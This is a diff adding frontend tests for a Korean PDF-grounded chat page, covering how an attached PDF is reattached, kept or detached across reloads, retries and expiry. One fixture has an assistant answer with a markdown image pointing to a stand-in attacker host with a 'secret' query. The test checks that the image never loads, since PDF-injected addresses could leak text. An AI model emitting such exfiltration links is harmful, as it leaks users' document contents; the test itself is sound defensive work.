@@ -100,6 +100,97 @@ describe('ConversationPage', () => {
     });
   });
 
+  it('attaches the PDF of the latest answer again after a reload', async () => {
+    const turn = { intent: null, status: 'done' as const, created_at: '2026-12-30T00:00:00Z' };
+    vi.mocked(fetchConversation).mockResolvedValue({
+      id: 'conv-1', title: '원고', created_at: '2026-12-30T00:00:00Z', updated_at: '2026-12-30T00:00:00Z',
+      turns: [
+        { ...turn, id: 'u1', seq: 1, role: 'user', content: '핵심은?', blocks: [] },
+        { ...turn, id: 'a1', seq: 2, role: 'assistant', content: '핵심입니다 [P3]. ![비밀](https://evil.example/?d=secret)',
+          blocks: [{ type: 'document_ref', id: 'doc-1', title: '내 원고', page_count: 9, read_pages: 9 }] },
+      ],
+    });
+    renderPage(null);
+    expect(await screen.findByLabelText('PDF 3쪽')).toHaveTextContent('3쪽');
+    // An address written by a PDF must not load by itself: it could carry the text out.
+    expect(document.querySelector('.conv-markdown img')).toBeNull();
+    const box = screen.getByRole('textbox', { name: '이어서 물어보세요' });
+    fireEvent.change(box, { target: { value: '한계는?' } });
+    fireEvent.keyDown(box, { key: 'Enter' });
+    await waitFor(() => expect(streamTurn).toHaveBeenCalled());
+    expect(vi.mocked(streamTurn).mock.calls[0]).toEqual(expect.arrayContaining([
+      '한계는?', { kind: 'document', id: 'doc-1', title: '내 원고' }]));
+
+    // The answer breaks, then the retry finds the PDF gone.
+    act(() => live!.onError('응답이 중간에 끊겼어요.', true));
+    fireEvent.click(await screen.findByRole('button', { name: '다시 시도' }));
+    expect(vi.mocked(streamTurn).mock.calls[1][1]).toBeNull();
+    // Deleted or expired meanwhile: say why, detach it, and offer no retry that must fail again.
+    act(() => { live!.onSourceGone!(); live!.onError('보관 기간(30일)이 지났어요.', false); });
+    expect(await screen.findByText('보관 기간(30일)이 지났어요.')).toBeTruthy();
+    expect(screen.queryByRole('group', { name: '이번 질문의 근거' })).toBeNull();
+    expect(screen.queryByRole('button', { name: '다시 시도' })).toBeNull();
+  });
+
+  it.each([
+    ['running', ''], ['error', '답변을 만드는 중 오류가 발생했습니다.'],
+  ] as const)('keeps the PDF attached when the reload finds a %s answer without a source', async (status, content) => {
+    const turn = { intent: null, created_at: '2026-12-30T00:00:00Z' };
+    vi.mocked(fetchConversation).mockResolvedValue({
+      id: 'conv-1', title: '원고', created_at: '2026-12-30T00:00:00Z', updated_at: '2026-12-30T00:00:00Z',
+      turns: [
+        { ...turn, id: 'u1', seq: 1, role: 'user', content: '핵심은?', status: 'done',
+          blocks: [{ type: 'research_ref', kind: 'document', id: 'doc-1' }] },
+        { ...turn, id: 'a1', seq: 2, role: 'assistant', content, status, blocks: [] },
+      ],
+    });
+    renderPage(null);
+    const chip = await screen.findByRole('group', { name: '이번 질문의 근거' });
+    expect(chip).toHaveTextContent('첨부한 PDF');
+    // The search would use the title, which is not known yet.
+    expect(within(chip).queryByRole('button', { name: '관련 논문 찾기' })).toBeNull();
+    if (status !== 'error') return;
+
+    // Once an answer names its source, the chip does too.
+    fireEvent.click(screen.getByRole('button', { name: '다시 시도' }));
+    await waitFor(() => expect(live).toBeTruthy());
+    act(() => live!.onBlock({ type: 'document_ref', id: 'doc-1', title: '내 원고', page_count: 9, read_pages: 9 }));
+    expect(chip).toHaveTextContent('내 원고');
+    expect(within(chip).getByRole('button', { name: '관련 논문 찾기' })).toBeTruthy();
+  });
+
+  it('detaches a deleted PDF when a plain retry after a reload finds it gone', async () => {
+    const turn = { intent: null, created_at: '2026-12-30T00:00:00Z' };
+    vi.mocked(fetchConversation).mockResolvedValue({
+      id: 'conv-1', title: '원고', created_at: '2026-12-30T00:00:00Z', updated_at: '2026-12-30T00:00:00Z',
+      turns: [
+        { ...turn, id: 'u1', seq: 1, role: 'user', content: '핵심은?', status: 'done',
+          blocks: [{ type: 'research_ref', kind: 'document', id: 'doc-1' }] },
+        { ...turn, id: 'a1', seq: 2, role: 'assistant', content: '', status: 'error', blocks: [] },
+      ],
+    });
+    renderPage(null);
+    fireEvent.click(await screen.findByRole('button', { name: '다시 시도' }));
+    await waitFor(() => expect(live).toBeTruthy());
+    act(() => { live!.onSourceGone!(); live!.onError('보관 기간(30일)이 지났어요.', false); });
+    expect(await screen.findByText('보관 기간(30일)이 지났어요.')).toBeTruthy();
+    expect(screen.queryByRole('group', { name: '이번 질문의 근거' })).toBeNull();
+  });
+
+  it('does not attach a PDF again once the reader took it off during the answer', async () => {
+    const turn = { intent: null, created_at: '2026-12-30T00:00:00Z' };
+    vi.mocked(fetchConversation).mockResolvedValue({
+      id: 'conv-1', title: '원고', created_at: '2026-12-30T00:00:00Z', updated_at: '2026-12-30T00:00:00Z',
+      turns: [{ ...turn, id: 'u1', seq: 1, role: 'user', content: '핵심은?', status: 'done',
+        blocks: [{ type: 'research_ref', kind: 'document', id: 'doc-1' }] }],
+    });
+    renderPage();
+    await waitFor(() => expect(live).toBeTruthy());
+    fireEvent.click(await screen.findByRole('button', { name: '참조 자료 해제' }));
+    act(() => live!.onBlock({ type: 'document_ref', id: 'doc-1', title: '내 원고', page_count: 9, read_pages: 9 }));
+    expect(screen.queryByRole('group', { name: '이번 질문의 근거' })).toBeNull();
+  });
+
   it('opens an R1 citation against the selected review rather than the first search hit', async () => {
     vi.mocked(getReviewReport).mockResolvedValue({
       session_id: 'r7', report_markdown: '# 근거 원문', num_papers: 1, created_at: '',
